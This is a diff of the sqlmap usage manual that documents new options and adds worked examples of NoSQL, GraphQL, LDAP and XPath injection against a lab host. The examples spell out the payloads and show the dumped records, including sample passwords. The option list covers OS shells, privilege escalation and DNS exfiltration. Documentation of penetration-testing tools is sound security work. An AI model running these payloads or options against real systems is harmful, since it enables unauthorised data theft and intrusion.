@@ -20,13 +20,16 @@ Options:
     -r REQUESTFILE      Load HTTP request from a file
     -g GOOGLEDORK       Process Google dork results as target URLs
     -c CONFIGFILE       Load options from a configuration INI file
+    --openapi=OPENAP..  Derive targets from OpenAPI/Swagger (file/URL)
+    --openapi-base=O..  Base URL for a host-less OpenAPI/Swagger spec
+    --openapi-tags=O..  Only derive targets from operations with these tag(s)
 
   Request:
     These options can be used to specify how to connect to the target URL
 
     -A AGENT, --user..  HTTP User-Agent header value
     -H HEADER, --hea..  Extra header (e.g. "X-Forwarded-For: 127.0.0.1")
-    --method=METHOD     Force usage of given HTTP method (e.g. PUT)
+    -X METHOD, --met..  Force usage of given HTTP method (e.g. PUT)
     --data=DATA         Data string to be sent through POST (e.g. "id=1")
     --param-del=PARA..  Character used for splitting parameter values (e.g. &)
     --cookie=COOKIE     HTTP Cookie header value (e.g. "PHPSESSID=a8d127e..")
@@ -34,15 +37,18 @@ Options:
     --live-cookies=L..  Live cookies file used for loading up-to-date values
     --load-cookies=L..  File containing cookies in Netscape/wget format
     --drop-set-cookie   Ignore Set-Cookie header from response
+    --http1.0           Use HTTP version 1.0 (old)
+    --http2             Use HTTP version 2 (experimental)
     --mobile            Imitate smartphone through HTTP User-Agent header
     --random-agent      Use randomly selected HTTP User-Agent header value
     --host=HOST         HTTP Host header value
     --referer=REFERER   HTTP Referer header value
     --headers=HEADERS   Extra headers (e.g. "Accept-Language: fr\nETag: 123")
-    --auth-type=AUTH..  HTTP authentication type (Basic, Digest, NTLM or PKI)
+    --auth-type=AUTH..  HTTP authentication type (Basic, Digest, Bearer, ...)
     --auth-cred=AUTH..  HTTP authentication credentials (name:password)
     --auth-file=AUTH..  HTTP authentication PEM cert/private key file
-    --ignore-code=IG..  Ignore (problematic) HTTP error code (e.g. 401)
+    --abort-code=ABO..  Abort on (problematic) HTTP error code(s) (e.g. 401)
+    --ignore-code=IG..  Ignore (problematic) HTTP error code(s) (e.g. 401)
     --ignore-proxy      Ignore system default proxy settings
     --ignore-redirects  Ignore redirection attempts
     --ignore-timeouts   Ignore connection timeouts
@@ -57,15 +63,18 @@ Options:
     --delay=DELAY       Delay in seconds between each HTTP request
     --timeout=TIMEOUT   Seconds to wait before timeout connection (default 30)
     --retries=RETRIES   Retries when the connection timeouts (default 3)
+    --retry-on=RETRYON  Retry request on regexp matching content (e.g. "drop")
     --randomize=RPARAM  Randomly change value for given parameter(s)
     --safe-url=SAFEURL  URL address to visit frequently during testing
     --safe-post=SAFE..  POST data to send to a safe URL
     --safe-req=SAFER..  Load safe HTTP request from a file
     --safe-freq=SAFE..  Regular requests between visits to a safe URL
     --skip-urlencode    Skip URL encoding of payload data
+    --skip-xmlencode    Skip safe encoding of payload data for SOAP/XML
     --csrf-token=CSR..  Parameter used to hold anti-CSRF token
     --csrf-url=CSRFURL  URL address to visit for extraction of anti-CSRF token
     --csrf-method=CS..  HTTP method to use during anti-CSRF token page visit
+    --csrf-data=CSRF..  POST data to send during anti-CSRF token page visit
     --csrf-retries=C..  Retries for anti-CSRF token retrieval (default 0)
     --force-ssl         Force usage of SSL/HTTPS
     --chunked           Use HTTP chunked transfer encoded (POST) requests
@@ -77,8 +86,7 @@ Options:
     These options can be used to optimize the performance of sqlmap
 
     -o                  Turn on all optimization switches
-    --predict-output    Predict common queries output
-    --keep-alive        Use persistent HTTP(s) connections
+    --no-keep-alive     Disable persistent HTTP(s) connections (Keep-Alive)
     --null-connection   Retrieve page length without actual HTTP response body
     --threads=THREADS   Max number of concurrent HTTP(s) requests (default 1)
 
@@ -88,11 +96,13 @@ Options:
 
     -p TESTPARAMETER    Testable parameter(s)
     --skip=SKIP         Skip testing for given parameter(s)
-    --skip-static       Skip testing parameters that not appear to be dynamic
+    --skip-static       Skip testing parameters that do not appear to be
+                        dynamic
     --param-exclude=..  Regexp to exclude parameters from testing (e.g. "ses")
     --param-filter=P..  Select testable parameter(s) by place (e.g. "POST")
     --dbms=DBMS         Force back-end DBMS to provided value
     --dbms-cred=DBMS..  DBMS authentication credentials (user:password)
+    --esperanto         Use the DBMS-agnostic enumeration engine
     --os=OS             Force back-end DBMS operating system to provided value
     --invalid-bignum    Use big numbers for invalidating values
     --invalid-logical   Use logical operations for invalidating values
@@ -102,6 +112,7 @@ Options:
     --prefix=PREFIX     Injection payload prefix string
     --suffix=SUFFIX     Injection payload suffix string
     --tamper=TAMPER     Use given script(s) for tampering injection data
+    --proof             Prove exploitation of the detected injection point(s)
 
   Detection:
     These options can be used to customize the detection phase
@@ -112,6 +123,7 @@ Options:
     --not-string=NOT..  String to match when query is evaluated to False
     --regexp=REGEXP     Regexp to match when query is evaluated to True
     --code=CODE         HTTP code to match when query is evaluated to True
+    --lengths           Compare pages based only on their content length
     --smart             Perform thorough tests only if positive heuristic(s)
     --text-only         Compare pages based only on the textual content
     --titles            Compare pages based only on their titles
@@ -122,14 +134,21 @@ Options:
 
     --technique=TECH..  SQL injection techniques to use (default "BEUSTQ")
     --time-sec=TIMESEC  Seconds to delay the DBMS response (default 5)
+    --disable-stats     Disable the statistical model for detecting the delay
+    --timeless          Use HTTP/2 timeless timing (faster, no delay)
     --union-cols=UCOLS  Range of columns to test for UNION query SQL injection
     --union-char=UCHAR  Character to use for bruteforcing number of columns
     --union-from=UFROM  Table to use in FROM part of UNION query SQL injection
-    --dns-domain=DNS..  Domain name used for DNS exfiltration attack
+    --union-values=U..  Column values to use for UNION query SQL injection
+    --dns-domain=DNS..  Domain name used for DNS exfiltration attack (or
+                        'interactsh' for zero-setup OOB)
     --second-url=SEC..  Resulting page URL searched for second-order response
     --second-req=SEC..  Load second-order HTTP request from file
 
   Fingerprint:
+    These options can be used to perform a back-end database management
+    system version fingerprint
+
     -f, --fingerprint   Perform an extensive DBMS version fingerprint
 
   Enumeration:
@@ -153,14 +172,15 @@ Options:
     --schema            Enumerate DBMS schema
     --count             Retrieve number of entries for table(s)
     --dump              Dump DBMS database table entries
-    --dump-all          Dump all DBMS databases tables entries
+    --dump-all          Dump entries of all DBMS database tables
     --search            Search column(s), table(s) and/or database name(s)
     --comments          Check for DBMS comments during enumeration
     --statements        Retrieve SQL statements being run on DBMS
+    --procs             Retrieve stored procedures/functions and their source
     -D DB               DBMS database to enumerate
     -T TBL              DBMS database table(s) to enumerate
     -C COL              DBMS database table column(s) to enumerate
-    -X EXCLUDE          DBMS database identifier(s) to not enumerate
+    --exclude=EXCLUDE   DBMS database identifier(s) to not enumerate
     -U USER             DBMS user to enumerate
     --exclude-sysdbs    Exclude DBMS system databases when enumerating tables
     --pivot-column=P..  Pivot column name
@@ -201,7 +221,7 @@ Options:
     --os-cmd=OSCMD      Execute an operating system command
     --os-shell          Prompt for an interactive operating system shell
     --os-pwn            Prompt for an OOB shell, Meterpreter or VNC
-    --os-smbrelay       One click prompt for an OOB shell, Meterpreter or VNC
+    --os-smbrelay       One-click prompt for an OOB shell, Meterpreter or VNC
     --os-bof            Stored procedure buffer overflow exploitation
     --priv-esc          Database process user privilege escalation
     --msf-path=MSFPATH  Local path where Metasploit Framework is installed
@@ -224,6 +244,7 @@ Options:
 
     -s SESSIONFILE      Load session from a stored (.sqlite) file
     -t TRAFFICFILE      Log all HTTP traffic into a textual file
+    --abort-on-empty    Abort data retrieval on empty results
     --answers=ANSWERS   Set predefined answers (e.g. "quit=N,follow=N")
     --base64=BASE64P..  Parameter(s) containing Base64 encoded data
     --base64-safe       Use URL and filename safe Base64 alphabet (RFC 4648)
@@ -235,7 +256,8 @@ Options:
     --crawl-exclude=..  Regexp to exclude pages from crawling (e.g. "logout")
     --csv-del=CSVDEL    Delimiting character used in CSV output (default ",")
     --charset=CHARSET   Blind SQL injection charset (e.g. "0123456789abcdef")
-    --dump-format=DU..  Format of dumped data (CSV (default), HTML or SQLITE)
+    --dump-file=DUMP..  Store dumped data to a custom file
+    --dump-format=DU..  Dump data format (CSV (default), HTML, SQLITE, JSONL)
     --encoding=ENCOD..  Character encoding used for data retrieval (e.g. GBK)
     --eta               Display for each output the estimated time of arrival
     --flush-session     Flush session files for current target
@@ -249,29 +271,50 @@ Options:
     --preprocess=PRE..  Use given script(s) for preprocessing (request)
     --postprocess=PO..  Use given script(s) for postprocessing (response)
     --repair            Redump entries having unknown character marker (?)
+    --report-json=RE..  Store run results to a JSON file
     --save=SAVECONFIG   Save options to a configuration INI file
     --scope=SCOPE       Regexp for filtering targets
-    --skip-heuristics   Skip heuristic detection of SQLi/XSS vulnerabilities
+    --skip-heuristics   Skip heuristic detection of vulnerabilities
     --skip-waf          Skip heuristic detection of WAF/IPS protection
     --table-prefix=T..  Prefix used for temporary tables (default: "sqlmap")
     --test-filter=TE..  Select tests by payloads and/or titles (e.g. ROW)
     --test-skip=TEST..  Skip tests by payloads and/or titles (e.g. BENCHMARK)
+    --time-limit=TIM..  Run with a time limit in seconds (e.g. 3600)
+    --unsafe-naming     Disable escaping of DBMS identifiers (e.g. "user")
     --web-root=WEBROOT  Web server document root directory (e.g. "/var/www")
+
+  Non-SQL injection:
+    These options can be used to test for non-SQL injection types
+
+    --graphql           Test for GraphQL injection
+    --ldap              Test for LDAP injection
+    --nosql             Test for NoSQL injection
+    --xpath             Test for XPath injection
+    --ssti              Test for server-side template injection
+    --xxe               Test for XML External Entity (XXE) injection
+    --hql               Test for HQL/JPQL (Hibernate ORM) injection
+    --oob-server=OOB..  Out-of-band server for blind '--xxe'
+    --oob-token=OOBT..  Authentication token for a self-hosted '--oob-server'
 
   Miscellaneous:
     These options do not fit into any other category
 
     -z MNEMONICS        Use short mnemonics (e.g. "flu,bat,ban,tec=EU")
     --alert=ALERT       Run host OS command(s) when SQL injection is found
-    --beep              Beep on question and/or when SQLi/XSS/FI is found
+    --beep              Beep on question and/or when vulnerability is found
     --dependencies      Check for missing (optional) sqlmap dependencies
     --disable-coloring  Disable console output coloring
+    --disable-hashing   Disable hash analysis on table dumps
+    --gui               Graphical user interface (Tkinter)
     --list-tampers      Display list of available tamper scripts
+    --no-logging        Disable logging to a file
+    --no-truncate       Disable console output truncation (e.g. long entr...)
     --offline           Work in offline mode (only use session data)
     --purge             Safely remove all content from sqlmap data directory
     --results-file=R..  Location of CSV results file in multiple targets mode
     --shell             Prompt for an interactive sqlmap shell
     --tmp-dir=TMPDIR    Local directory for storing temporary files
+    --tui               Textual user interface (ncurses)
     --unstable          Adjust options for unstable connections
     --update            Update sqlmap
     --wizard            Simple wizard interface for beginner users
@@ -349,6 +392,18 @@ Sample content of a bulk file provided as an argument to this option:
     www.target2.com/vuln2.asp?id=1
     www.target3.com/vuln3/id/1*
 
+### Derive targets from an OpenAPI/Swagger definition
+
+Options: `--openapi`, `--openapi-base` and `--openapi-tags`
+
+Instead of enlisting URLs by hand, sqlmap can build the target list straight from an [OpenAPI/Swagger](https://www.openapis.org/) definition (v2 or v3, JSON or YAML) with `--openapi`, given either a local file or a URL. For each operation in the spec sqlmap synthesizes a concrete request - path, method, path/query parameters and, where applicable, a JSON body - and then tests those requests exactly as if they had been provided directly:
+
+```
+$ python sqlmap.py --openapi swagger.json --batch
+```
+
+When the specification does not carry a server URL (a host-less spec), provide it with `--openapi-base` (e.g. `--openapi-base "http://192.168.30.7/api"`). To narrow the scope to a subset of the API, `--openapi-tags` restricts target derivation to operations carrying the given tag(s), for instance `--openapi-tags "users,auth"`.
+
 ### Load HTTP request from a file
 
 Option: `-r`
@@ -381,7 +436,7 @@ Option: `-g`
 
 It is also possible to test and inject on GET parameters based on results of your Google dork.
 
-This option makes sqlmap negotiate with the search engine its session cookie to be able to perform a search, then sqlmap will retrieve Google first 100 results for the Google dork expression with GET parameters asking you if you want to test and inject on each possible affected URL.
+With this option sqlmap retrieves Google's first 100 results for the Google dork expression, and for each returned URL that carries GET parameters asks you whether you want to test and inject on it.
 
 For example:
 
@@ -465,13 +520,13 @@ Note that also the HTTP `Cookie` header is tested against SQL injection if the `
 
 Option and switch: `--user-agent` and `--random-agent`
 
-By default sqlmap performs HTTP requests with the following `User-Agent` header value:
+By default sqlmap performs HTTP requests with a `User-Agent` header value of the form:
 
-    sqlmap/1.0-dev-xxxxxxx (http://sqlmap.org)
+    sqlmap/1.x.x.x#dev (https://sqlmap.org)
 
 However, it is possible to fake it with the option `--user-agent` by providing custom User-Agent as the option's argument.
 
-Moreover, by providing the switch `--random-agent`, sqlmap will randomly select a `User-Agent` from the `./txt/user-agents.txt` textual file and use it for all HTTP requests within the session.
+Moreover, by providing the switch `--random-agent`, sqlmap will randomly select a `User-Agent` from the `./data/txt/user-agents.txt` textual file and use it for all HTTP requests within the session.
 
 Some sites perform a server-side check of HTTP `User-Agent` header value and fail the HTTP response if a valid `User-Agent` is not provided, its value is not expected or is blacklisted by a web application firewall or similar intrusion prevention system. In this case sqlmap will show you a message as follows:
 
@@ -730,11 +785,11 @@ Switch: `--skip-urlencode`
 
 Depending on parameter placement (e.g. GET) its value could be URL encoded by default. In some cases, back-end web servers do not follow RFC standards and require values to be send in their raw non-encoded form. Use `--skip-urlencode` in those kind of cases.
 
-# Bypass anti-CSRF protection
+### Bypass anti-CSRF protection
 
-Options: `--csrf-token` and `--csrf-url`
+Options: `--csrf-token`, `--csrf-url` and `--csrf-retries`
 
-Lots of sites incorporate anti-CSRF protection in form of tokens, hidden field values that are randomly set during each page response. sqlmap will automatically try to recognize and bypass that kind of protection, but there are options `--csrf-token` and `--csrf-url` that can be used to further fine tune it. Option `--csrf-token` can be used to set the name of the hidden value that contains the randomized token. This is useful in cases when web sites use non-standard names for such fields. Option `--csrf-url` can be used for retrieval of the token value from arbitrary URL address. This is useful if the vulnerable target URL doesn't contain the necessary token value in the first place, but it is required to extract it from some other location.
+Lots of sites incorporate anti-CSRF protection in form of tokens, hidden field values that are randomly set during each page response. sqlmap will automatically try to recognize and bypass that kind of protection, but there are options `--csrf-token` and `--csrf-url` that can be used to further fine tune it. Option `--csrf-token` can be used to set the name of the hidden value that contains the randomized token. This is useful in cases when web sites use non-standard names for such fields. Option `--csrf-url` can be used for retrieval of the token value from arbitrary URL address. This is useful if the vulnerable target URL doesn't contain the necessary token value in the first place, but it is required to extract it from some other location. When token retrieval is itself flaky, `--csrf-retries` sets how many times sqlmap will retry fetching a fresh token (default `0`).
 
 ### Force usage of SSL/HTTPS
 
@@ -748,11 +803,12 @@ Option: `--eval`
 
 In case that user wants to change (or add new) parameter values, most probably because of some known dependency, he can provide to sqlmap a custom python code with option `--eval` that will be evaluated just before each request.
 
-For example:
+Because `--eval` executes arbitrary Python, it is guarded against accidental (or config-file-smuggled) code execution: sqlmap will refuse to run unless the environment variable `SQLMAP_UNSAFE_EVAL=1` is explicitly set. For example:
 
 ```
-$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1&hash=c4ca4238a0b9238\
-20dcc509a6f75849b" --eval="import hashlib;hash=hashlib.md5(id).hexdigest()"
+$ SQLMAP_UNSAFE_EVAL=1 python sqlmap.py -u "http://www.target.com/vuln.php?id=1&\
+hash=c4ca4238a0b9238120dcc509a6f75849b" --eval="import hashlib;hash=hashlib.md5(\
+id.encode()).hexdigest()"
 ```
 
 Each request of such run will re-evaluate value of GET parameter `hash` to contain a fresh MD5 hash digest for current value of parameter `id`.
@@ -767,28 +823,20 @@ Switch: `-o`
 
 This switch is an alias that implicitly sets the following options and switches:
 
-* `--keep-alive`
 * `--null-connection`
 * `--threads=3` if not set to a higher value.
 
+(Persistent HTTP connections are already used by default, so `-o` no longer needs to enable them. Note that `--null-connection` is skipped automatically when it would be incompatible with the current run, e.g. with `--data`, `--text-only`, `--titles`, `--string`, `--not-string`, `--regexp` or `--tor`.)
 
 Read below for details about each switch.
 
-### Output prediction
-
-Switch: `--predict-output`
-
-This switch is used in inference algorithm for sequential statistical prediction of characters of value being retrieved. Statistical table with the most promising character values is being built based on items given in `txt/common-outputs.txt` combined with the knowledge of current enumeration used. In case that the value can be found among the common output values, as the process progresses, subsequent character tables are being narrowed more and more. If used in combination with retrieval of common DBMS entities, as with system table names and privileges, speed up is significant. Of course, you can edit the common outputs file according to your needs if, for instance, you notice common patterns in database table names or similar.
-
-Note that this switch is not compatible with `--threads` switch.
-
 ### HTTP Keep-Alive
 
-Switch: `--keep-alive`
+Switch: `--no-keep-alive`
 
-This switch instructs sqlmap to use persistent HTTP(s) connections.
+Persistent (Keep-Alive) HTTP(s) connections are **used by default**, since reusing a connection across requests is a substantial speed-up for the many small requests that blind techniques generate. Use `--no-keep-alive` to opt out and close the connection after each request.
 
-Note that this switch is incompatible with `--proxy` switch.
+Keep-Alive is compatible with an HTTP(s) proxy (`--proxy`); sqlmap pools the tunneled socket per origin. It is, however, disabled automatically when it cannot work reliably, for instance with HTTP authentication or with `--chunked` transfer-encoding.
 
 ### HTTP NULL connection
 
@@ -807,11 +855,9 @@ Option: `--threads`
 It is possible to specify the maximum number of concurrent HTTP(S) requests that sqlmap is allowed to do.
 This feature relies on [multi-threading](http://en.wikipedia.org/wiki/Multithreading) concept and inherits both its pro and its cons.
 
-This features applies to the brute-force switches and when the data fetching is done through any of the blind SQL injection techniques. For the latter case, sqlmap first calculates the length of the query output in a single thread, then starts the multi-threading. Each thread is assigned to retrieve one character of the query output. The thread ends when that character is retrieved - it takes up to 7 HTTP(S) requests with the bisection algorithm implemented in sqlmap.
+This features applies to the brute-force switches and when the data fetching is done through any of the blind SQL injection techniques. For the latter case, sqlmap first calculates the length of the query output in a single thread, then starts the multi-threading. Each thread is assigned to retrieve one character of the query output. The thread ends when that character is retrieved - with the bisection algorithm this typically takes about seven HTTP(S) requests for an ASCII character (fewer for common characters when Huffman coding kicks in during dumping, and more for multi-byte/Unicode characters).
 
 The maximum number of concurrent requests is set to **10** for performance and site reliability reasons.
-
-Note that this option is not compatible with switch `--predict-output`.
 
 ## Injection
 
@@ -819,7 +865,7 @@ These options can be used to specify which parameters to test for, provide custo
 
 ### Testable parameter(s)
 
-Options: `-p`, `--skip` and `--param-exclude`
+Options: `-p`, `--skip`, `--param-exclude`, `--param-filter` and `--skip-static`
 
 By default sqlmap tests all GET parameters and POST parameters. When the value of `--level` is >= **2** it tests also HTTP `Cookie` header values. When this value is >= **3** it tests also HTTP `User-Agent` and HTTP `Referer` header value for SQL injections. It is however possible to manually specify a comma-separated list of parameter(s) that you want sqlmap to test. This will bypass the dependence on value of `--level` too. 
 
@@ -832,6 +878,10 @@ For instance, to skip testing for HTTP header `User-Agent` and HTTP header `Refe
 There is also a possibility to exclude certain parameters from testing based on a regular expression run on their names. In those kind of cases user can use option `--param-exclude`.
 
 For instance, to skip testing for parameters which contain string `token` or `session` in their names, provide `--param-exclude="token|session"`.
+
+Conversely, `--param-filter` restricts testing to parameters found in a given location, by place name (e.g. `--param-filter="POST"` to test only POST parameters, ignoring GET/Cookie/headers).
+
+Finally, `--skip-static` tells sqlmap to skip parameters that do not appear to be dynamic (i.e. whose value has no observable effect on the response), which can save a lot of requests on forms full of inert fields.
 
 #### URI injection point
 
@@ -872,32 +922,51 @@ By default sqlmap automatically detects the web application's back-end database 
 * Sybase
 * SAP MaxDB
 * Informix
-* MariaDB
-* Percona
-* MemSQL
-* TiDB
-* CockroachDB
 * HSQLDB
 * H2
 * MonetDB
 * Apache Derby
-* Amazon Redshift
 * Vertica
 * Mckoi
 * Presto
 * Altibase
 * MimerSQL
+* ClickHouse
 * CrateDB
+* Cubrid
+* InterSystems Cache
+* eXtremeDB
+* FrontBase
+* Raima Database Manager
+* Virtuoso
+* Snowflake
+* Spanner
+* SAP HANA
+
+In addition, sqlmap recognizes and fingerprints the following forks, each of which is handled as its parent system for enumeration and exploitation:
+
+* MariaDB
+* Percona
+* MemSQL
+* TiDB
+* Doris
+* StarRocks
+* CockroachDB
+* Amazon Redshift
 * Greenplum
 * Drizzle
 * Apache Ignite
-* Cubrid
-* InterSystems Cache
+* Aurora
+* EnterpriseDB
+* Yellowbrick
 * IRIS
-* eXtremeDB
-* FrontBase
+* YugabyteDB
+* OpenGauss
+* DM8
+* Trino
+* DuckDB
 
-If for any reason sqlmap fails to detect the back-end DBMS once a SQL injection has been identified or if you want to avoid an active fingerprint, you can provide the name of the back-end DBMS yourself (e.g. `postgresql`). For MySQL and Microsoft SQL Server provide them respectively in the form `MySQL  <version>` and `Microsoft SQL Server  <version> `, where ` <version>` is a valid version for the DBMS; for instance `5.0` for MySQL and `2005` for Microsoft SQL Server.
+If for any reason sqlmap fails to detect the back-end DBMS once a SQL injection has been identified or if you want to avoid an active fingerprint, you can provide the name of the back-end DBMS yourself (e.g. `postgresql`). A version can be appended after the name for any of the supported systems (`<name> <version>`); it is most useful for MySQL and Microsoft SQL Server, e.g. `MySQL 5.0` and `Microsoft SQL Server 2005`.
 
 In case you provide `--fingerprint` together with `--dbms`, sqlmap will only perform the extensive fingerprint for the specified database management system only, read below for further details. 
 
@@ -1036,6 +1105,18 @@ rmation_schema.tables/**/group/**/bY/**/x)a)
 [...]
 ```
 
+### DBMS-agnostic enumeration
+
+Switch: `--esperanto`
+
+Ordinarily sqlmap enumerates by dispatching DBMS-specific SQL from `queries.xml` once the back-end DBMS has been fingerprinted. `--esperanto` switches to a **DBMS-agnostic** enumeration engine that discovers the dialect and extracts data through the confirmed injection oracle alone, without relying on a prior positive fingerprint or on hand-written per-DBMS queries. It is useful against uncommon or hard-to-fingerprint back-ends, and against boolean/blind oracles where only a yes/no channel is available.
+
+### Prove exploitation of the detected injection point(s)
+
+Switch: `--proof`
+
+When `--proof` is given, sqlmap does not stop at reporting that a parameter is injectable: for each confirmed injection point it performs an extra, self-contained demonstration that the injection is genuinely exploitable (e.g. reading back a value through the very technique that was detected) and prints that evidence. This is helpful for reporting and for weeding out borderline detections, since a point that cannot be proven exploitable is flagged as such.
+
 ## Detection
 
 These options can be used to customize the detection phase.
@@ -1077,6 +1158,10 @@ In cases when user knows that the distinction of a `True` query from a `False` o
 
 In cases with lot of active content (e.g. scripts, embeds, etc.) in the HTTP responses' body, you can filter pages (switch `--text-only`) just for their textual content. This way, in a good number of cases, you can automatically tune the detection engine.
 
+Switch: `--lengths`
+
+In cases where a `True` and a `False` response differ only in their raw size (e.g. a body whose content is highly dynamic but whose *length* is stable per branch), the switch `--lengths` tells sqlmap to base the `True`/`False` distinction purely on the response content **length** rather than on its content. This is a coarser but sometimes more robust oracle for pages that resist the default content-based comparison.
+
 ## Techniques
 
 These options can be used to tweak testing of specific SQL injection techniques.
@@ -1104,23 +1189,240 @@ Note that the string must include stacked queries technique letter, `S`, when yo
 
 ### Non-SQL injection techniques
 
-Options: `--nosql`, `--graphql`, `--ldap`, `--xpath` and `--ssti`
+Options: `--nosql`, `--graphql`, `--ldap`, `--xpath`, `--ssti`, `--xxe` and `--hql`
 
-Besides classic SQL injection, sqlmap can also detect and exploit several other server-side injection types, each enabled by its own switch:
+Besides classic SQL injection, sqlmap can also detect and exploit several other server-side injection classes, each enabled by its own dedicated switch:
 
-* `--nosql`: NoSQL injection
-* `--graphql`: GraphQL injection
+* `--nosql`: NoSQL injection (MongoDB/CouchDB operator injection, Elasticsearch/Solr `query_string`, Neo4j Cypher, ArangoDB AQL, Couchbase N1QL, DynamoDB PartiQL, MongoDB `$where`)
+* `--graphql`: injection reached *through* a GraphQL endpoint (GraphQL is the transport; the underlying flaw is reported as SQL or NoSQL injection in the resolver)
 * `--ldap`: LDAP injection
 * `--xpath`: XPath injection
-* `--ssti`: server-side template injection
+* `--ssti`: server-side template injection (Jinja2, Twig, Mako, Freemarker, Velocity, Thymeleaf, SpringEL, ERB, Pug, Handlebars, Struts2/OGNL)
+* `--xxe`: XML External Entity (XXE) injection
+* `--hql`: HQL/JPQL (Hibernate ORM) injection
 
-Each of these techniques is self-contained: it confirms the injection and extracts what that particular vector can reach, so the SQL enumeration options (e.g. `--banner`, `--dbs`, `--tables` and `--dump`) do not apply and are ignored. For server-side template injection, where the engine allows it, `--os-cmd` and `--os-shell` run operating system commands through the template engine. As with SQL injection, these techniques honor `--level` (for instance, `Cookie` parameters are only tested from `--level 2`).
+Only one of these switches may be used per run. Each technique is **self-contained**: it confirms the injection and automatically extracts (or exploits) whatever that particular vector can reach, so the SQL enumeration options (e.g. `--banner`, `--dbs`, `--tables`, `--dump`) do not map onto these back-ends and are ignored. Being auxiliary/independent switches, they auto-exploit as far as the vector safely allows - dumping the reachable collection/document/directory, walking the XML tree, reading files, or (for SSTI, where the engine permits it) advising and running OS commands. As with SQL injection, they honor `--level` (for instance, `Cookie` parameters are only tested from `--level 2`).
+
+Blind extraction across these engines is careful about *unknown* observations: a transport failure, a WAF/rate-limit page, a back-end error or an ambiguous oracle reading is treated as **inconclusive** (retried, then the affected value/row is aborted or marked partial) rather than being silently coerced into a wrong bit - so recovered data is either trustworthy or visibly flagged as partial.
+
+#### NoSQL injection (`--nosql`)
+
+Example against a MongoDB-backed search endpoint:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/mongo/search?name=luther" -p name --nosql --batch
+
+[...]
+[xx:xx:03] [INFO] testing NoSQL injection on GET parameter 'name'
+[xx:xx:03] [INFO] GET parameter 'name' is vulnerable to NoSQL injection (back-end: 'MongoDB')
+---
+Parameter: name (GET)
+    Type: NoSQL injection
+    Title: MongoDB operator injection
+    Payload: name[$ne]=oadhlxtukv
+---
+[xx:xx:03] [INFO] GET parameter 'name' can be coerced always-true with 'name[$ne]=oadhlxtukv' (e.g. authentication/filter bypass)
+[xx:xx:03] [INFO] the always-true payload returns additional records (in-band data exposure)
+NoSQL: GET parameter 'name' in-band records [5]:
++----------+------------------------------------+-------------------+
+| column_1 | column_2                           | column_3          |
++----------+------------------------------------+-------------------+
+| 1        | luther                             | blisset           |
+| 2        | fluffy                             | bunny             |
+| 3        | wu                                 | ming              |
+| 4        | sqlmap/1.0-dev (http://sqlmap.org) | user agent header |
+| 5        | null                               | nameisnull        |
++----------+------------------------------------+-------------------+
+[xx:xx:03] [INFO] NoSQL scan complete
+```
+
+#### GraphQL injection (`--graphql`)
+
+Point sqlmap at the GraphQL endpoint itself; it introspects the schema, enumerates injectable argument slots and confirms an oracle. GraphQL is treated as a *transport* - the finding is reported as SQL (or NoSQL) injection reached via GraphQL, and once an oracle is retained the back-end is enumerated as usual:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/graphql" --graphql --batch
+
+[...]
+[xx:xx:16] [INFO] Query.user(username:) is vulnerable to SQL injection via GraphQL (boolean-based)
+---
+Parameter: Query.user(username:) (string)
+    Type: SQL injection
+    Title: SQL injection via GraphQL (boolean-based)
+    Transport: GraphQL
+    Payload: {user:user(username:\"' OR '1'='1\") { id name surname }}
+---
+[xx:xx:20] [INFO] back-end DBMS: 'SQLite'
+GraphQL back-end DBMS: SQLite
+[xx:xx:20] [INFO] using aliased query batching to accelerate blind extraction
+[xx:xx:20] [INFO] banner: '3.49.2'
+[xx:xx:21] [INFO] fetching tables
+GraphQL database tables [2]:
++-------+
+| table |
++-------+
+| creds |
+| users |
++-------+
+[...]
+GraphQL dump of table 'users' [5]:
++----+--------+------------+
+| id | name   | surname    |
++----+--------+------------+
+| 1  | luther | blisset    |
+| 2  | fluffy | bunny      |
+| 3  | wu     | ming       |
+| 4  | NULL   | nameisnull |
+| 5  | anon   | anonimov   |
++----+--------+------------+
+[xx:xx:28] [INFO] GraphQL scan complete
+```
+
+Mutation slots are considered automatically only when no query slot yields an oracle, and only a *read-like* mutation (e.g. `login`, `verify`, `token`) is driven for bulk enumeration - a write-like mutation is reported but not repeatedly executed.
+
+#### LDAP injection (`--ldap`)
+
+Example against an OpenLDAP-backed search (output trimmed):
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/ldap/search?q=x" --ldap --batch
+
+[...]
+[xx:xx:40] [INFO] GET parameter 'q' is vulnerable to LDAP injection (back-end: 'OpenLDAP')
+---
+Parameter: q (GET)
+    Type: LDAP injection
+    Title: LDAP in-band data exposure
+    Payload: q=x*)(objectClass=*
+---
+[xx:xx:44] [INFO] in-band data exposure: 20 record(s)
+LDAP: GET parameter 'q' in-band entries:
++---------+-------------------------------------------+-------------------+----------------------+----------+--------------+
+| dc      | dn                                        | cn                | mail                 | uid      | userPassword |
++---------+-------------------------------------------+-------------------+----------------------+----------+--------------+
+| example | dc=example,dc=com                         |                   |                      |          |              |
+|         | uid=luther,ou=users,dc=example,dc=com     | Luther Blisset    | luther@example.com   | luther   | s3cr3t       |
+|         | uid=fluffy,ou=users,dc=example,dc=com     | Fluffy Bunny      | fluffy@example.com   | fluffy   | carrot       |
+|         | uid=ada,ou=users,dc=example,dc=com        | Ada Lovelace      | ada@example.com      | ada      | lovelace     |
+| [...]   |                                           |                   |                      |          |              |
++---------+-------------------------------------------+-------------------+----------------------+----------+--------------+
+[xx:xx:44] [INFO] LDAP scan complete
+```
+
+When the point exposes only a boolean oracle rather than in-band data, sqlmap blind-enumerates the directory entry-by-entry and attribute-by-attribute; an inconclusive next-entry probe marks the dump partial instead of silently ending it.
+
+#### XPath injection (`--xpath`)
+
+sqlmap confirms the injection and then blindly walks the whole XML document tree, recovering element names, attributes and text (output trimmed - a full walk of a large document takes a while):
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/xpath/search?q=x" --xpath --batch
+
+[...]
+[xx:xx:54] [INFO] GET parameter 'q' is vulnerable to XPath injection (back-end: 'lxml / libxml2')
+---
+Parameter: q (GET)
+    Type: XPath injection
+    Title: XPath boolean-based blind
+    Payload: q=x') or true() or ('
+---
+[xx:xx:54] [INFO] walking XML document tree (depth limit: 32)
+[xx:xx:57] [INFO] discovered element: 'directory'
+[xx:xx:01] [INFO] discovered element: 'department'
+[xx:xx:08] [INFO]   attribute: @name='IT Operations'
+[xx:xx:09] [INFO] discovered element: 'user'
+[xx:xx:12] [INFO]   attribute: @id='1'
